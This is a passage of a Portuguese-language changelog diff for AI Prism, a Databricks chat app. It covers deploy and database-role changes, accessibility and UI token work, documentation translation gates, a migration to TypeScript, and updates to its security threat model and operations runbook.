+- **Um `permission denied` (42501) no SP não troca mais para a identidade do usuário**: o app avisa
+  no log, pede uma rodada de grants (no máximo a cada 5 minutos, sem esperar por ela) e devolve o
+  erro original. Os outros motivos de fallback (login recusado, role inexistente, conexão) não
+  mudaram.
+- **`deploy.sh` e `deploy.ps1`**: o job de auto-config agora roda antes do `apps deploy`; logo antes
+  de publicar o código o script abre o hand-off de dono para o SP (`node scripts/migrate.mjs
+  prepare`) e, a partir daí, toda saída roda `node scripts/migrate.mjs up --role <SP>` como quem faz o
+  deploy (dono do banco), que aplica os grants ou, com a 0002 ainda adiada, só fecha o hand-off. O
+  deploy só termina com sucesso com o hand-off fechado. A credencial do banco é gerada pela CLI e
+  nunca é impressa. Sem `node` no PATH o hand-off nunca é aberto e o deploy falha no fim.
+  A limpeza fica armada desde antes do `prepare` (também em falha ou interrupção depois do commit dele):
+  antes de publicar o código ela só revoga (`node scripts/migrate.mjs close --role <SP>`), depois roda o
+  `up --role`.
+- **Job de auto-config**: passa as tabelas do app de quem faz o deploy ao `ai_prism_owner` (sem abrir
+  o hand-off do SP), cria `app_admins` como `ai_prism_owner` e não concede mais `CREATE` no `public`
+  nem no banco ao SP.
+- **`App.jsx` dividido** (1.211 → 80 linhas): o estado vive em `client/src/app/hooks/`
+  (`useSettingsState`, `useSessions`, `useTurnStream`, `useStudios`, `useDeckFocus`) e o layout em
+  `client/src/app/{Shell,Header,ChatView,Toasts}.jsx`. `makeSSEHandler` agora mora em
+  `useTurnStream.js`, com testes unitários.
+- **Cabeçalho cabe em 390 px**: em telas de toque (ponteiro grosso) todos os controles do cabeçalho
+  (menu, modelo, Tools, taxímetro, Configurações) são alvos de 44 × 44 px; com mouse, Tools e
+  taxímetro ficam em 36 px; o ícone de Tools fica visível; o taxímetro vira só o ícone no celular; o seletor de
+  modelo trunca o nome. Todos os botões do cabeçalho têm nome acessível (axe `button-name` = 0 no
+  cabeçalho; no total das 16 telas medidas, 24 → 16).
+- **Seletor de modelo**: sem texto fixo em português ("Modelos via AI Gateway", "visão" agora vêm do
+  catálogo de UI), três modelos **Recomendados** no topo, **Mais modelos** agrupado por provedor e com
+  busca (sem acento, sem caixa), e o selo de imagem só aparece na minoria ("Só texto" quando a maioria
+  aceita imagens).
+- **Popovers do cabeçalho** (modelo, tools, taxímetro): `role="dialog"`, `aria-expanded`, **Esc**
+  fecha e devolve o foco ao botão; setas navegam na lista de modelos. O do taxímetro também fecha ao
+  trocar de conversa ou de rota.
+- **Toasts**: `role="status"` (ou `alert` para erros), ícone de erro na cor `--danger` (não mais na
+  cor da marca), o tempo para sumir pausa com o mouse ou o foco em cima, e a pilha fica acima dos
+  estúdios (`z-toast`).
+- **Selo de contagem das Tools** neutro (era vermelho e parecia "2 alertas").
+- Comentário do `Header.jsx` documenta os alvos de toque de 44 px (todo controle do cabeçalho em tela de toque; Tools e taxímetro ficam em 36 px com mouse).
+- **Compositor acessível**: a caixa segue o padrão combobox do ARIA 1.1 (um contêiner
+  `role=combobox` dono da lista; o `textarea` dentro dele mantém o papel nativo de campo de várias
+  linhas, sem `role` próprio, então o axe fica limpo), com autocomplete em lista (sugestões do `/`
+  em `role=listbox`/`option`, opção ativa via `aria-activedescendant`, contagem anunciada numa
+  região `polite`); o menu `+` é um botão de menu (`role=menu`/`menuitem`); setas navegam, Esc fecha
+  sem perder o texto; foco visível pelo token
+  `--focus-ring` na borda do compositor; botões de remover anexo com nome ("Remover relatorio.csv").
+- **Alvos maiores**: enviar, parar, `+`, microfone e modo de voz com 44 px no celular e 36 px a
+  partir de `md`; a caixa de texto passa de 20 para 32 px de altura no desktop.
+- **Enviar desabilitado usa o token de desabilitado** (`--disabled-bg`/`--disabled-text`) em vez do
+  acento a 40 % de opacidade; o botão ativo usa `--accent-strong`.
+- **Colar anexa qualquer arquivo da área de transferência**, não só imagens; arrastar e soltar
+  mantém o destaque estável e mostra uma dica.
+- **Ditado no idioma da interface** (era sempre pt-BR).
+- **Cores do gráfico vêm dos tokens** (ou de `--chart-1…5` / `--chart-neutral` do design system):
+  numa comparação de duas séries o período anterior fica neutro e o atual na cor primária, nunca o
+  vermelho da marca no período anterior; o PNG exportado usa as mesmas cores.
+- **Cards de artefato com uma anatomia só** (ícone, título, meta, ação principal, secundária) e
+  layout por container query: na coluna estreita ao lado de um estúdio as ações descem para baixo do
+  título em vez de espremê-lo. O teaser do documento vem do primeiro parágrafo, sem sintaxe de tabela.
+- **Raciocínio num `<details>` nativo**; a região da resposta é `aria-live="polite"` com
+  `aria-busy` enquanto o texto chega.
+- **Ações das mensagens**: botões de ícone com `aria-label`, ≥ 32 px com mouse e ≥ 44 px em toque;
+  nas mensagens do usuário as ações aparecem com um toque no celular; a barra de ações some em
+  linhas vazias ou com erro, inclusive numa resposta parcial que termina com aviso de erro (ali o
+  **Tentar de novo** é a única ação; modelo, tokens e custo continuam visíveis).
+- **Idioma de fallback da interface é o inglês**: navegadores em idiomas que a UI não traz
+  (francês, alemão, japonês…) recebem a interface em inglês, não em português. pt/en/es continuam
+  detectados como antes (`client/src/lib/i18n.jsx`).
+- **Barra lateral na ordem esperada**: Nova conversa, Buscar conversas, conversas, e conta +
+  Configurações por último, no canto inferior esquerdo. Trilho recolhido com alvos de 44 px,
+  nomes acessíveis e tooltips; ações de linha (renomear, excluir) acessíveis por teclado e por
+  toque, não só por hover.
+- **Gaveta no celular é um diálogo modal**: o foco entra e fica preso, Esc e a área escurecida
+  fecham, e o foco volta ao botão de menu; fechada, sai da ordem de Tab.
+- **Histórico acessível**: landmark `<main>`, busca, ordenação e caixas de seleção com nome
+  (Lighthouse a11y era 62), alvos de 32/44 px, exclusão em massa na cor de perigo, estados vazios e
+  sem resultado terminam numa ação.
+- **Skeletons com o formato das linhas** que substituem, anunciados uma vez para leitores de tela.
+- **Troca de tema com transição de 200 ms**; instantânea com `prefers-reduced-motion`.
+- **Backfill do ledger de custos virou migração de dados do dono**: a cópia única do histórico
+  anterior ao ledger lia as mensagens de todos os usuários a cada processo; agora é
+  `node scripts/migrate.mjs backfill-usage`, rodado uma vez pelo dono do banco (desliga e religa o
+  `FORCE` na própria transação; idempotente). A função não usada `getUsageStats` (leitura entre
+  usuários) saiu.
+- **Correção de preços semeados só numa requisição de admin**: `model_catalog_overrides` é tabela
+  de admin; a correção roda na primeira requisição de um admin e só é marcada como feita depois de
+  rodar.
+- **Testes**: `server/isolation.test.js` roda `db.js` como o papel não-dono `ai_prism_app`
+  (`scripts/ci/pg-roles.sql`) e passa de 10 para 19 casos (8 tabelas que faltavam e um `SELECT`
+  cru por tabela); novo `server/rls.test.js` (16 casos). A CI cria o papel e exige
+  `--expect server/isolation.test.js=19 --expect server/rls.test.js=16`.
+- **Guia do usuário (pt-BR, es)**: a seção de gráficos ganhou as quatro visões de análise
+  (tabela dinâmica, mapa de calor, dispersão e histograma); as traduções deixam de estar
+  marcadas como desatualizadas.
+- `docs/i18n.json`: `allowMissing` agora lista só as páginas da fase C
+  (`mcp-microsoft-graph`, `performance`, `ui-tokens`); `docs/i18n-status.md` regenerado.
+- `callMcpTool` aceita `{ timeoutMs, throwOnError, signal }`; sem opções, o comportamento é o de
+  antes para todos os chamadores.
+- O alias legado `WEB_SEARCH_CONNECTION` só vale como nome de três partes de MCP Service; o
+  caminho antigo que caía na primeira tool do servidor foi removido.
+- **`WEB_SEARCH_PRICE_PER_1K_USD` vale para todos os provedores.** O preço do env agora vence os
+  preços embutidos de Brave (USD 5), Tavily (USD 8) e SearXNG (0), como o desenho previa; um preço
+  definido pelo admin (`tool:web_search:<provedor>` ou `tool:web_search`) continua vencendo o env.
+- **`POST /api/admin/web-search/verify` verifica uma entrada por chamada.** O corpo
+  `{ entry, kind }` nomeia a linha da cadeia; a rota faz exatamente uma busca real nela (antes
+  fazia uma por backend configurado, consumindo cota de todos os provedores a cada clique).
+  Entrada inválida ou desatualizada responde 400 sem chamar provedor; o limite de 10 s passa a ser
+  por admin e por entrada.
+- **`GET /api/admin/web-search/status` informa `offReason`** (`kill_switch`, `backend_off`,
+  `invalid_backend`, `none_configured`, ou `null` com a cadeia preenchida), um código fixo sem
+  valores de configuração.
+- `generateDeckFromOutline` aceita `usageKind` (padrão `chat`, inalterado no deck escrito no texto).
+- `server/turn.js` (mínimo): o loop de tools passa `{ model, send, artifacts, toolCallId }` no
+  contexto da tool, soma o uso da geração do artefato no turno, e `finishTurn` aplica o stage antes da
+  expansão do deck — o mesmo caminho em `/api/chat`, `/continue` e `/regenerate`.
+- Fake gateway (`scripts/fake-gateway.mjs`): cenário `[fake:tool:<nome>]` com `[fake:args:<base64url>]`
+  e o roteador de intenção falso reconhece planilha.
+- **`docs/operations.md` §7**: diz que o teto de 8 conexões do pool do SP está no código (não existe
+  `PG_POOL_MAX`; `PG_POOL_IDLE_TIMEOUT_MS` é a única configuração do pool lida do ambiente) e o que a
+  medição mostrou sobre ele.
+- **Gravações da resposta com uma única fonte de SQL** (`server/ownerScopedWrites.js`): novos
+  helpers que recebem o `client` (`updateOwnedChartCandidates`, `insertOwnedMessage`,
+  `insertOwnedDeck`, `insertOwnedSpreadsheet`, `insertOwnedDocument`), com o mesmo predicado de dono;
+  `saveSessionChartCandidates`, `addMessage`, `createDeck`, `createSpreadsheet` e `createDocument` em
+  `server/db.js` viram wrappers de uma linha sobre eles. `saveSessionChartCandidates` passa a responder
+  404 para uma sessão que não é do chamador (antes não gravava nada, em silêncio). As linhas de uso do
+  turno são emitidas depois que a transação confirma, nunca dentro dela.
+- **O estúdio de deck diz o limite**: uma nota grande demais mostra, embaixo do campo, qual slide
+  passou do limite de 9 MiB; o salvamento falha como qualquer falha de salvar ("Não foi possível
+  salvar" + Tentar de novo) sem enviar nada, e a nota continua editável. Uma imagem acima de 6 MiB
+  ou além da 4ª avisa que não foi anexada. Mensagens em português, inglês e espanhol
+  (`client/src/components/deck/deckInputBudgets.js`).
+- **Gateway falso de testes** (`scripts/fake-gateway.mjs`): `gw.hold(match)` segura requisições e
+  `gw.aborted` registra quem desistiu delas (é assim que os testes observam o cancelamento); cenário
+  `[fake:deck]` com um `deck-outline` de 3 slides e uma `<section>` por slide materializado; o roteador
+  de intenção marca `deck` em pedidos de apresentação. O teste de paridade das 3 rotas agora cobre
+  também uma rodada de tool e um deck.
+- **Configurações como diálogo acessível**: o modal agora é `role="dialog"` com `aria-modal` e
+  título associado; o foco entra ao abrir, Tab/Shift+Tab ficam presos dentro, e Escape, o botão
+  de fechar (agora com nome) ou **Concluído** fecham e devolvem o foco ao botão exato que abriu.
+  Diálogos aninhados (editor e upload de skill, inspetor de design system) seguem a mesma regra
+  e o Escape fecha só o mais interno (`client/src/lib/useModalDialog.js`).
+- **Abas agrupadas, no máximo sete**: Pessoal (Preferências, Conexões MCP), Workspace (Skills,
+  Design system) e Administração (Modelos, Ferramentas, Administradores). Tom e prompt de sistema
+  passaram para dentro de Preferências e o Catálogo MCP para dentro de Ferramentas; os links
+  antigos (`tone`, `mcp-catalog`) continuam abrindo a seção certa (`client/src/lib/settingsNav.js`).
+  No celular, uma lista em dois níveis (Pessoal / Organização) com esmaecimento nas bordas.
+- **Modelos (LLM) em linhas recolhidas**: cada modelo ocupa uma linha e abre para edição sob
+  demanda; 15 modelos passam de ~5.000 px para ~1.000 px. Preço inválido (negativo, não
+  numérico) é apontado no próprio campo e não é salvo; "1,5" é aceito como 1.5.
+  Ao adicionar um modelo sem preço conhecido, os custos de entrada e saída têm rótulo visível
+  acima do campo, cada campo vazio ou inválido é marcado com a própria mensagem, e uma falha ao
+  salvar mantém os valores digitados.
+- **Estados explícitos de salvamento**: "Salvo" ao lado da alteração e erro que fica até a
+  próxima tentativa, nos modelos, ferramentas, catálogo MCP e administradores; validação de
+  campos obrigatórios dentro do editor de skill (antes o aviso aparecia atrás do diálogo).
+- **Chaves de verdade**: todos os liga/desliga (ferramentas, catálogo MCP, skills, notificações)
+  são `role="switch"` com `aria-checked` e nome; rótulos acima dos campos; modelo de imagem em
+  **Avançado**, com o padrão da organização marcado como "Recomendado".
+- **Só tokens**: nos arquivos de Configurações, cores hex fixas 36 → 0, cores cruas do Tailwind
+  (`red-400`, `amber-500`, `text-white`…) e tamanhos em px arbitrários → tokens, e `style={{` 30 → 13
+  (só geometria calculada e dados do design system). A prévia de tema lê as cores de
+  `styles/tokens.css`; cores de marca dos provedores e cores padrão do DS viraram dados
+  (`lib/providerColors.js`, `lib/dsDefaults.js`).
+- **Teclado**: ←/→ trocam de slide (fora de campos de texto); Esc sai primeiro do campo, depois da
+  seleção, depois do modo de edição (deck) ou do editor (documento), e só então fecha o estúdio.
+  Sair com alterações não salvas pede confirmação (diálogo acessível, foco no botão seguro).
+- **Celular**: os estúdios ocupam a tela como diálogo, com botão Voltar e o gesto de voltar do
+  sistema fechando o estúdio; o título do deck quebra em até duas linhas.
+- **Alvos de toque** dos estúdios com no mínimo 32 px (40 px no celular), todos com nome acessível.
+- **Tokens**: cores e tamanhos dos estúdios e do inspetor passam a vir do `tokens.css` (escala
+  tipográfica no lugar de 47 tamanhos arbitrários); o "papel" da planilha continua com as cores da
+  pasta exportada (dados do design system).
+- Rótulos da árvore de camadas do inspetor traduzidos (antes "Título", "Bloco"… fixos em português).
+- **Contraste e daltonismo verificados, não presumidos** (`blockData.test.js`): a paleta categórica de cada
+  tema é testada a partir de `tokens.css` (≥ 3:1 sobre o cartão do gráfico; distância ΔE ≥ 7 entre todos os
+  pares em protanopia/deuteranopia/tritanopia simuladas, ≥ 15 entre as duas primeiras cores). O par mais
+  próximo hoje é `--warning` × `--accent` no tema claro em protanopia (ΔE 7,9). O rótulo de cada célula do
+  mapa de calor fica ≥ 4,5:1; na faixa média da rampa, onde nenhum token de texto chega lá, ele vai sobre um
+  chip opaco `--surface`.
+- **Duas séries de dispersão/pivot não são mais tratadas como "período anterior × atual"** (`blockData.js`):
+  a regra cinza + cor primária vale só para barra, linha e área.
+- **Documentação em inglês como fonte canônica, gate de i18n estrito**: `docs/mcp-microsoft-graph.md` agora é escrito em inglês, com traduções pt-BR e es; ADRs, templates de issue/PR, `CODE_OF_CONDUCT.md` (Contributor Covenant 2.1 oficial, com links para as traduções oficiais), `.env.example` e o cabeçalho do `CHANGELOG.md` também em inglês (os templates dizem que English, Português ou Español são bem-vindos). A linha do `CONTRIBUTING.md` sobre `--fail-on-skip` reflete que skips com `[infra-skip:` passam como aviso (nos 3 idiomas).
+- **Marcador `code-translated` com hash**: um bloco de código traduzido só é aceito com `<!-- i18n: code-translated en=<sha256-12> -->`, em que o hash é do corpo do bloco em inglês; `scripts/check-docs-i18n.mjs` rejeita marcador sem hash ou desatualizado (+ testes), e os marcadores existentes foram corrigidos.
+- **Caminhos `server/*.js` obsoletos nos docs**: após as conversões para `.ts` (W3-9a..e), README, SECURITY, CONTRIBUTING, ADRs e docs apontam para os arquivos reais. Novo `scripts/check-docs-paths.mjs` (+ testes, rodam em `npm test`) falha em qualquer caminho `server/**/*.js` citado em docs que não exista (isenta `CHANGELOG.md`/`changelog.d/`, o placeholder `server/foo.*` e caminhos de pacotes).
+- **`docs/ui-tokens.md` em pt-BR e es, gate estrito**: o guia de tokens de design agora tem tradução em português (Brasil) e espanhol (es marcada `machine`), incluindo as regras finais de foco (remoção, utilitários `transparent` e `/0` cancelam positivos do mesmo tipo, e o modificador `!` é ignorado). Com isso `allowMissing` em `docs/i18n.json` ficou vazio e `node scripts/check-docs-i18n.mjs --ci --strict` passa.
+- **Notebook instalador em inglês**: `Instalar AI Prism.py` agora é `Install AI Prism.py`, com instruções, campos (`catalog`, `action` = `check`/`install`, `source`, `cli_zip`, `serverless` = `yes`/`no`, `lakebase_minutes_until_sleep`, `usage_policy_id`, `tags`), mensagens e comentários em inglês, para facilitar a instalação por clientes de fora do Brasil. O comportamento não muda. A exportação da pasta do projeto ignora tanto o notebook novo quanto o antigo (`Instalar AI Prism`), para que um zip antigo nunca o copie para o bundle. Os docs seguem em EN/pt-BR/es.
+- **Modelo de ameaças e FAQ de segurança atualizados** (`docs/security-threat-model.md`, `docs/security-faq.md`): cada linha G1–G14 com status e evidência `arquivo:função` ou PR verificados na main. Corrigidas afirmações que a Onda 2 tornou falsas (sem RLS, sem teste de isolamento, descrições MCP só truncadas, logs sem redação, CI sem scan). G3 (verificação do certificado do Postgres, opt-in via `PG_SSL_CA`/`PG_SSL_VERIFY`) e G9 (`npm audit` só relatório) seguem abertas, com dono e próximo passo; G11 passa a mitigada (logger estruturado e redigido). Novos controles C20–C22 e itens G-live-6/7.
+- **Correlação trilha de auditoria × logs** (`docs/security-threat-model.md` §6.1): com `APP_AUDIT_HASH_KEY` o `actor_hash` (`h2:` + HMAC) não casa com o `user_hash` dos logs, de propósito; comando para o operador que tem o segredo calcular os dois.
+- **Governança de frota** (`docs/fleet-governance.md`): tags, versão (`/api/health`), atribuição de custo e usage policy corrigidos; nova seção sobre App Spaces (Beta) com links para a documentação oficial da Databricks.
+- **Runbook** (`docs/operations.md` §4–§7): deploy com `deploy.sh` e passo a passo completo (inclui `migrate.mjs prepare` e `up --role`), rollback por ambiente, papéis e RLS (§6.10), alertas → ações (§6.11), limites atualizados; marcador `### CI (ephemeral Lakebase branch)` reservado.
+- **`docs/adr/README.md`** passa a indexar todos os ADRs com status, em inglês.
+- **Rodada de revisão (QA/arquitetura)**: FAQ Q2/Q5/Q10 reescritas (conversas de projeto, identidade SP × OBO × fallback para o papel do chamador), nova lacuna **G15** (fallback do Lakebase sob papel com `BYPASSRLS`, aberta), runbook §6.7 sem SQL que devolve 0 linhas por RLS, e correções de limites (idle do pool 2 min, suspensão 600 s, TLS ligado por padrão, `withTx`). A pertinência a projeto passa a ser descrita como `aip_my_project_ids()` a partir da migração 0008 (ADR 0016), com `aip_project_rank` só para o nível do papel.
+- **Atualização após N2, N4 e W3-6**: FAQ Q2 e modelo de ameaças citam a leitura de admin do ledger (`aipa_admin_read`, migração 0010, ADR 0015), a pertinência de projeto por `aip_my_project_ids()` desde a migração 0008 (ADR 0016), os chats temporários (migração 0011) e a linha de contagem `ephemeral.started` na `admin_audit` (`aipe_started_insert`); índice de ADRs inclui 0015 e 0016.
+- **`docs/operations.md` §3, §4, §5.1, §5.2** (en, pt-BR, es): telemetria verificada num workspace real (os spans chegam em cerca de um minuto; o aviso sobre `grpc` caiu), spans HTTP de servidor, caminho do alerta ao trace em três cliques, S4 medido por span, alertas A2 e A7. `dashboards/README.md` passa a documentar o terceiro dashboard.
+- **Descrições dos modelos** no seletor seguem o idioma da interface (inglês, português e espanhol);
+  modelos desconhecidos ou com descrição editada por um admin mantêm o texto salvo.
+- **Varredura de acessibilidade e movimento (W3-8).** Todo `outline-none` sem substituto de foco foi
+  removido nos componentes do cliente (o anel global de `:focus-visible` continua valendo), os z-index
+  arbitrários viraram degraus da escala (`z-modal-nested`, `z-editor`), os tamanhos de fonte legados
+  (`text-xs`, `text-sm`, `text-[11px]` etc.) migraram para a escala tipográfica de seis degraus, e o fundo
+  escurecido dos diálogos usa o token `bg-scrim`. Um teste estático (`client/src/a11yBudget.test.js`) falha
+  se voltar `outline-none` sem foco, z-index arbitrário, mais de 6 tamanhos de fonte ou valores avulsos de
+  estilo acima do orçamento. `docs/ui-tokens.md` documenta a escala tipográfica, a de z-index, a regra do
+  anel de foco e a de alvos de toque.
+- **Módulos folha do servidor agora em TypeScript estrito.** `server/usage`, `serving`, `authz`,
+  `requestIdentity`, `runIdentity`, `resourceTags`, `fifoLimiter` e `toolRouting` passam de `.js`
+  para `.ts` sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora
+  com tipos que o `npm run typecheck` verifica. Erros de tipo aparecem no CI em vez de em produção.
+- **O runner de testes descobre `*.test.ts` e `*.test.mts`.** `node tests/run.mjs` e o job de testes
+  do CI rodam esses arquivos nativamente (Node ≥ 22.18), e `tests/runner.test.mjs` falha se algum
+  `*.test.*` versionado ficar fora da lista, para que nenhum teste deixe de rodar em silêncio. Os
+  testes dos módulos convertidos viraram `.test.ts`, e `authz` ganhou o seu primeiro teste.
+- **O job de typecheck do CI não tem mais fallback.** Ele sempre roda `npm run typecheck`
+  (antes passava com um aviso se o script não existisse).
+- **`CONTRIBUTING.md` (EN, pt-BR, es) documenta a receita de conversão para TypeScript**, a mesma
+  para as próximas levas.
+- **Mais módulos folha do servidor em TypeScript estrito.** `server/toolMetadata`, `toolRecap`,
+  `mcpCredentials`, `files`, `transcribe`, `imageStore` e `warehouse` passam de `.js` para `.ts`
+  sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com tipos
+  que o `npm run typecheck` verifica. Erros de tipo nesses módulos aparecem no CI em vez de em
+  produção. Os testes de `toolMetadata`, `toolRecap` e `mcpCredentials` viraram `.test.ts`, com as
+  mesmas asserções.
+- **Mais módulos folha do servidor em TypeScript estrito.** `server/vectorSearch`, `genie`, `skills`,
+  `compaction`, `web`, `a2aGuard`, `externalMcp` e `mcpClient` passam de `.js` para `.ts` sem nenhuma
+  mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com tipos que o
+  `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas asserções) e
+  os importadores apontam para o caminho `.ts`. Erros de tipo aparecem no CI em vez de em produção.
+- **Mais módulos do servidor em TypeScript estrito.** `server/access`, `audit`, `memory`, `retention`,
+  `artifactTools`, `artifactPersist`, `ownerScopedWrites`, `turnLock`, `telemetry`, `costs`, `models`,
+  `orgInstructions`, `identityBinding`, `log`, `sse`, `csrfGuard` e `securityHeaders` passam de `.js`
+  para `.ts` sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com
+  tipos que o `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas
+  asserções) e os importadores apontam para o caminho `.ts`. O teste que proíbe `console.*` em `server/`
+  passou a olhar também os arquivos `.ts`. Erros de tipo aparecem no CI em vez de em produção.
+- **Busca na web e middlewares do servidor em TypeScript estrito.** Todos os módulos de
+  `server/webSearch/` (cadeia de provedores MCP-first, adaptadores Brave/Tavily/SearXNG, disponibilidade
+  por usuário, erros) e de `server/middleware/` (`auth`, `requireAdmin`, `ensureReady`, `rateLimit`,
+  `requestId`, `security`, `index`) passam de `.js` para `.ts` sem nenhuma mudança de comportamento: os
+  mesmos exports, assinaturas, retornos e a mesma ordem dos middlewares, agora com tipos que o
+  `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas asserções) e os
+  importadores apontam para o caminho `.ts`. Erros de tipo aparecem no CI em vez de em produção.
+- **Núcleo do servidor em TypeScript estrito, grupo a (motor de turno, tools e LLM).** Os módulos
+  `server/turn`, `tools`, `llm`, `mcpWarm`, `analysis`, `blocks` e `version` passam de `.js` para `.ts`
+  sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com tipos que
+  o `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas asserções) e
+  os importadores apontam para o caminho `.ts`. Erros de tipo aparecem no CI em vez de em produção.
+- **Camada de banco do servidor em TypeScript estrito.** `server/db.ts` e os módulos de `server/db/`
+  (`admin`, `adminUsage`, `backfillUsage`, `ephemeral`, `grants`, `memory`, `migrate`, `pool`,
+  `projects`, `rls`, `turnCommit`) passam de `.js` para `.ts` sem nenhuma mudança de comportamento: os
+  mesmos exports, assinaturas e retornos, agora com tipos que o `npm run typecheck` verifica. Os testes
+  `migrate`, `pgSsl`, `searchVectorAnn`, `schemaAiPrism` e `turnCommit` viraram `.test.ts` (as mesmas
+  asserções), os importadores e as referências nos documentos apontam para o caminho `.ts`, e o teste de
+  lint que garante `withClient(` só em `server/db/pool.ts` passou a varrer também arquivos `.ts`.
+  Erros de tipo aparecem no CI em vez de em produção. Corrige também um comentário que ainda dizia que
+  o caminho ANN da busca vetorial dá "a resposta exata": ela é exata só quando a completude é provada,
+  senão volta para a consulta exata.
+- **As rotas HTTP do servidor em TypeScript estrito.** Todos os módulos de `server/routes/` (admin, custos,
+  decks, templates de deck, documentos, imagens, MCP, memória, mensagens, modelos, projetos, sessões,
+  skills, planilhas, busca de ferramentas, busca na web, saúde e arquivos estáticos) passam de `.js` para
+  `.ts` sem nenhuma mudança de comportamento: as mesmas rotas, a mesma cadeia de middlewares, os mesmos
+  exports, assinaturas e retornos, agora com tipos que o `npm run typecheck` verifica. Os testes das rotas
+  viraram `.test.ts` (as mesmas asserções). Cada `.js` em `server/routes/` ficou como um re-export de uma
+  linha, porque o `server/index.js` (ainda em JavaScript) os importa por esse caminho.
+- **Módulos de deck e exportação do servidor agora em TypeScript estrito.** `deckHtmlGenerate`,
+  `deckHtmlPolicy`, `deckHtmlStream`, `decks`, `pptxIngest`, `docx-export`, `xlsx-export`,
+  `templatePayload`, `sanitizeDsHtml`, `projectContext` e `server/lib/*` (`artifactReadOnly`,
+  `deckRevision`, `embeddings`, `tweak`) passam de `.js` para `.ts` sem nenhuma mudança de
+  comportamento: os mesmos exports, assinaturas e retornos, agora com tipos que o
+  `npm run typecheck` verifica. Os testes desses módulos viraram `.test.ts`, com as mesmas
+  asserções, e as referências de caminho nos documentos foram atualizadas.
+- **Camada base do cliente (`lib/**`, `hooks/**`, `api`, `a11yBudget`, `chartExport`, `pdfExport`)
+  agora em TypeScript estrito.** Os módulos que todo componente importa passam de `.js` para
+  `.ts` sem nenhuma mudança de comportamento na interface: os mesmos exports, assinaturas e
+  retornos, agora com tipos que o `npm run typecheck` verifica. Os catálogos de idioma `pt` e `es`
+  são tipados contra o catálogo `en`, então uma chave faltando ou sobrando vira erro de tipo antes
+  do teste de paridade. Os testes desses módulos viraram `.test.ts`, com as mesmas asserções, e o
+  teste de orçamento de acessibilidade passa a varrer também componentes `.tsx`. A receita de
+  conversão do cliente (props, eventos, testes) entrou no `CONTRIBUTING.md`, em português,
+  inglês e espanhol, para os próximos grupos de componentes.
+- **Tipos do React 18 e do Vite no projeto.** `@types/react` e `@types/react-dom` entram como
+  devDependencies (nada vai para o bundle) e o `tsconfig.json` passa a incluir `vite/client`.
+- **Casca do app (`App`, `main`, `app/**` e `lib/i18n`) agora em TypeScript estrito.** O ponto de
+  entrada, a casca de layout, a visão do chat, o cabeçalho, os avisos (toasts), as telas de erro e
+  os hooks de sessões, configurações, estúdios, foco do deck e turnos passam de `.js`/`.jsx` para
+  `.ts`/`.tsx` sem nenhuma mudança de comportamento na interface: os mesmos exports, props e
+  retornos, sem alteração de marcação, classes ou atributos de acessibilidade. Os tipos agora
+  descrevem a conversa, as mensagens do turno, as rotas e o catálogo de modelos, e o
+  `npm run typecheck` os verifica. Os testes desses módulos viraram `.test.ts`, com as mesmas
+  asserções.
+- **Componentes da raiz do cliente (`client/src/components/*`) agora em TypeScript estrito.** Os 37
+  componentes e módulos da pasta (Sidebar, Composer, Message, as telas de configurações, os três
+  estúdios de apresentação, planilha e documento, os seletores de modelo e ferramentas, entre outros)
+  passam de `.jsx` para `.tsx` sem nenhuma mudança de comportamento: os mesmos exports, props,
+  marcação, classes e atributos de acessibilidade, agora com tipos que o `npm run typecheck`
+  verifica. O teste de pureza de tokens das configurações (`settingsTokens.test.ts`) continua lendo
+  os fontes, agora `.tsx`.
+- **Blocos, mensagem, compositor e boas-vindas do cliente agora em TypeScript estrito.** Os 28
+  módulos de `components/blocks`, `message`, `composer` e `welcome` passam de `.js`/`.jsx` para
+  `.ts`/`.tsx` sem nenhuma mudança de comportamento: mesmos exports, props, marcação, classes e
+  atributos de acessibilidade, agora com tipos que o `npm run typecheck` verifica. Os testes
+  desses módulos viraram `.test.ts`, com as mesmas asserções.
+- **O Tailwind e a auditoria de tokens passam a varrer também `.ts`/`.tsx`.** Sem isso, as classes
+  usadas só em componentes `.tsx` seriam removidas do CSS final.
+- **Projetos, deck, estúdios e custos no cliente agora em TypeScript estrito.** Os 30 módulos de
+  `components/projects`, `components/deck`, `components/studio` e `components/costs` passam de
+  `.js`/`.jsx` para `.ts`/`.tsx` sem nenhuma mudança de comportamento na interface: os mesmos
+  exports, props e retornos, sem alteração de marcação, classes, `aria` ou estilos, e os iframes
+  do editor de slides mantêm o `sandbox` e a checagem de origem das mensagens como estavam. Os
+  formatos de projeto, membro, arquivo e chat, e a fila de salvamento dos estúdios, agora têm tipos
+  verificados pelo `npm run typecheck`. Os 9 testes desses módulos viraram `.test.ts`, com as mesmas
+  asserções, e o teste estático dos estúdios passa a procurar as importações `.tsx`. As
+  referências a esses arquivos em `SECURITY.md`, no modelo de ameaças e no ADR 0015 foram
+  atualizadas (EN, pt-BR e es).
+- A aba de Configurações passa de, no máximo, 7 para 8 itens para administradores quando agentes estão ligados
+  (`MAX_VISIBLE_TABS`); com agentes desligados, continuam 7.
+- **Agentes agendados e MCP Apps: runbook de operação com o que foi medido ao vivo.** `docs/operations.md` ganha a seção 6.15
+  (ativar com `AGENTS_ENABLED` e o interruptor do administrador, permissões do service principal, consultas de
+  monitoramento, desativar e reverter) e a 6.16 (MCP Apps). A linha da 6.14 que dizia que nada inicia o núcleo da execução
+  foi corrigida. O modelo de ameaças ganha a seção 3.2 (execuções sem supervisão) e a governança de frotas ganha a linha de
+  custo dos agentes agendados. A 6.16 registra que o Unity AI Gateway repassa `extensions`, o `_meta` das tools e o
+  `resources/read`, que o proxy do Apps não altera os cabeçalhos da View, e que um servidor MCP hospedado no Databricks Apps
+  exige `CAN_USE` para o service principal da conexão. O que não foi observado (suspensão do Lakebase, o slot seguinte a um
+  revoke, a captura de uma View em um turno de chat real) está marcado como não verificado. Sem mudança de código.
+- The model and tool loop of a chat turn moved from `server/turn.ts` into `server/modelToolLoop.ts`, with no change in behaviour for chat, continue and regenerate.
+- Os logs de `server/routes/studioAgents.ts` registram só o código (ou a classe) do erro e os ids
